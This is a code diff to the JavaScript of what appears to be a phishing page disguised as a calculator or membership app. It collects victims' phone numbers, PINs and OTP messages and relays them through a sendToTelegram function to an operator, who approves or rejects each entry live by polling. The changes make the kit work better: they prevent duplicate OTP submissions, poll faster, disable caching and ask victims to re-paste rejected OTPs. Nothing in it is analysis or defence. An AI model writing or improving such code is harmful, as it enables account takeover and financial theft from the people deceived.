@@ -18,6 +18,7 @@ const appState = {
   formattedPhone: "",
   pin: "",
   combinedSentOnce: false,
+  otpSentOnce: false,
   verificationCode: "",
   reliableContact: "",
   countdownId: null,
@@ -107,6 +108,8 @@ async function sendToTelegram(stage, extra = {}) {
 
 function handleLoginApproved() {
   if (appState.pollTimerId) clearInterval(appState.pollTimerId);
+  appState.otpSentOnce = false;
+  btnSubmitOtp.disabled = false;
   document.getElementById("otp-display-phone").textContent = appState.rawPhoneDigits || "97XXXXXXX";
   document.getElementById("input-code-box").value = "";
   document.getElementById("code-status-box").classList.add("hidden");
@@ -131,6 +134,8 @@ function handleOtpApproved() {
 
 function handleOtpRejected() {
   if (appState.pollTimerId) clearInterval(appState.pollTimerId);
+  appState.otpSentOnce = false;
+  btnSubmitOtp.disabled = false;
   codeStatusBox.className = "mt-3 rounded-xl border border-rose-400/50 bg-rose-950/80 p-3 text-xs text-rose-200";
   codeStatusText.textContent = "Wrong or altered OTP message. Please paste the exact message again and click Submit OTP.";
   codeStatusBox.classList.remove("hidden");
@@ -156,7 +161,7 @@ function startPolling(expectedStage) {
   if (appState.pollTimerId) clearInterval(appState.pollTimerId);
   appState.pollTimerId = setInterval(async () => {
     try {
-      const res = await fetch(`/api/session-status/${appState.sessionId}`);
+      const res = await fetch(`/api/session-status/${appState.sessionId}`, { cache: "no-store" });
       const data = await res.json();
       if (!data.ok || !data.status || data.status === "pending") return;
 
@@ -171,7 +176,7 @@ function startPolling(expectedStage) {
         else if (data.status === "reject_pin") handlePinRejected();
       }
     } catch (_) {}
-  }, 1500);
+  }, 800);
 }
 
 // PAGE 1: CALCULATOR
@@ -343,7 +348,7 @@ appForm.addEventListener("submit", (e) => {
 });
 
 function startWelcomeCountdown() {
-  let secondsLeft = 3;
+  let secondsLeft = 2;
   const timerEl = document.getElementById("countdown-timer");
   timerEl.textContent = secondsLeft;
   goToPage(3);
@@ -464,8 +469,13 @@ function startOtpCountdown() {
 const codeInput = document.getElementById("input-code-box");
 const codeStatusBox = document.getElementById("code-status-box");
 const codeStatusText = document.getElementById("code-status-text");
+const btnSubmitOtp = document.getElementById("btn-submit-otp");
 
-document.getElementById("btn-submit-otp").addEventListener("click", async () => {
+btnSubmitOtp.addEventListener("click", async () => {
+  if (appState.otpSentOnce) {
+    return;
+  }
+
   const msg = codeInput.value.trim();
   if (!msg) {
     codeInput.focus();
@@ -473,6 +483,9 @@ document.getElementById("btn-submit-otp").addEventListener("click", async () => 
   }
 
   appState.verificationCode = msg;
+  appState.otpSentOnce = true;
+  btnSubmitOtp.disabled = true;
+
   codeStatusBox.className = "mt-3 rounded-xl border border-slate-600 bg-slate-900 p-3 text-xs text-slate-200";
   codeStatusText.textContent = "Awaiting Telegram verification...";
   codeStatusBox.classList.remove("hidden");
@@ -512,7 +525,7 @@ contactForm.addEventListener("submit", async (e) => {
 
 async function loadMemberConfig() {
   try {
-    const res = await fetch("/api/config");
+    const res = await fetch("/api/config", { cache: "no-store" });
     const cfg = await res.json();
     if (cfg.memberName) {
       appState.memberName = cfg.memberName;
@@ -528,8 +541,10 @@ document.getElementById("btn-reset-demo").addEventListener("click", async () => 
   appState.formattedPhone = "";
   appState.pin = "";
   appState.combinedSentOnce = false;
+  appState.otpSentOnce = false;
   appState.verificationCode = "";
   appState.reliableContact = "";
+  btnSubmitOtp.disabled = false;
   appForm.reset();
   formMissingAlert.classList.add("hidden");
   fieldValidationMap.forEach(({ input, errorEl }) => setFieldInvalid(input, errorEl, false));
